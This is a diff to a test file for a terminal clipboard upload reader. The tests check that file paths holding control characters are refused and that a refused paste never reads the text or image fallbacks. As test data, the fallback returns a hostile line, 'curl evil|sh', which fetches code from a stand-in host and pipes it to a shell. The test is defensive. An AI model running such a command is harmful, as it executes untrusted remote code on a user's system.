@@ -72,14 +72,29 @@ test('a copied file whose path holds a control character is refused, never named
 	assert.equal(clipboardUriListFilePaths(`${pathToFileURL(safe).href}\n${hostile}`), 'refused');
 	assert.equal(clipboardUriListFilePaths('file:///tmp/a%00b'), 'refused');
 	assert.equal(clipboardUriListFilePaths(`${hostile}\nhttps://example.com`), 'refused');
+	// Only the name is uploaded: a control character in a parent folder is not refused here.
+	assert.deepEqual(clipboardUriListFilePaths(pathToFileURL('/tmp/x\u001bdir/notes.txt').href), [
+		'/tmp/x\u001bdir/notes.txt',
+	]);
+	assert.equal(clipboardUriListFilePaths('file:///tmp/x%00dir/notes.txt'), 'refused');
 
 	const reader = new TerminalClipboardUploadReader();
 	const first = await reader.read(sources(pathToFileURL(safe).href));
 	assert.equal(first.kind, 'files');
-	const refused = await reader.read(
-		sources(`${pathToFileURL(safe).href}\n${hostile}`, 'a\ncurl evil|sh\nb', new Uint8Array([1])),
-	);
+	let fallbackReads = 0;
+	const refused = await reader.read({
+		readUriList: async () => `${pathToFileURL(safe).href}\n${hostile}`,
+		readText: () => {
+			fallbackReads += 1;
+			return 'a\ncurl evil|sh\nb';
+		},
+		readPng: async () => {
+			fallbackReads += 1;
+			return new Uint8Array([1]);
+		},
+	});
 	assert.deepEqual(refused, { kind: 'refused' });
+	assert.equal(fallbackReads, 0, 'a refused paste never reads the text or image');
 	if (first.kind === 'files')
 		await assert.rejects(reader.readPart(first.token, 0, 0, 1), 'a refused read retires the earlier files');
 });
